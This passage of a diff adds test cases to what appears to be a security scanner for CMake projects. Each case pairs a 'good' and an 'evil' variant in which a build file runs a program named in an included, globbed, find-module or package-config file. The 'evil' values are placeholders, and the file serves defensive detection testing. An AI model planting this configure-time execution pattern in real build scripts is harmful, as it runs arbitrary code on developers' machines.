+execute_process(COMMAND ${T}))x"}}, {{"v/x.cmake", R"x(set(T evil))x"}, {"CMakeLists.txt", R"x(foreach(m x y)
+  include(v/${m}.cmake)
+endforeach()
+execute_process(COMMAND ${T}))x"}}},
+    {"program from a file that file(GLOB) finds", {{"v/x.cmake", R"x(set(T good))x"}, {"CMakeLists.txt", R"x(file(GLOB L v/*.cmake)
+foreach(m ${L})
+  include(${m})
+endforeach()
+execute_process(COMMAND ${T}))x"}}, {{"v/x.cmake", R"x(set(T evil))x"}, {"CMakeLists.txt", R"x(file(GLOB L v/*.cmake)
+foreach(m ${L})
+  include(${m})
+endforeach()
+execute_process(COMMAND ${T}))x"}}},
+    {"program from a find module of the project", {{"cmake/FindFoo.cmake", R"x(set(T good))x"}, {"CMakeLists.txt", R"x(list(APPEND CMAKE_MODULE_PATH ${CMAKE_SOURCE_DIR}/cmake)
+find_package(Foo)
+execute_process(COMMAND ${T}))x"}}, {{"cmake/FindFoo.cmake", R"x(set(T evil))x"}, {"CMakeLists.txt", R"x(list(APPEND CMAKE_MODULE_PATH ${CMAKE_SOURCE_DIR}/cmake)
+find_package(Foo)
+execute_process(COMMAND ${T}))x"}}},
+    {"program from the description of a package in the project", {{"d/foo-config.cmake", R"x(set(T good))x"}, {"CMakeLists.txt", R"x(find_package(foo PATHS ${CMAKE_SOURCE_DIR}/d)
+execute_process(COMMAND ${T}))x"}}, {{"d/foo-config.cmake", R"x(set(T evil))x"}, {"CMakeLists.txt", R"x(find_package(foo PATHS ${CMAKE_SOURCE_DIR}/d)
+execute_process(COMMAND ${T}))x"}}},
 };
 const char* outcome(const Report& r) {
     if (!r.findings.empty()) return "found";
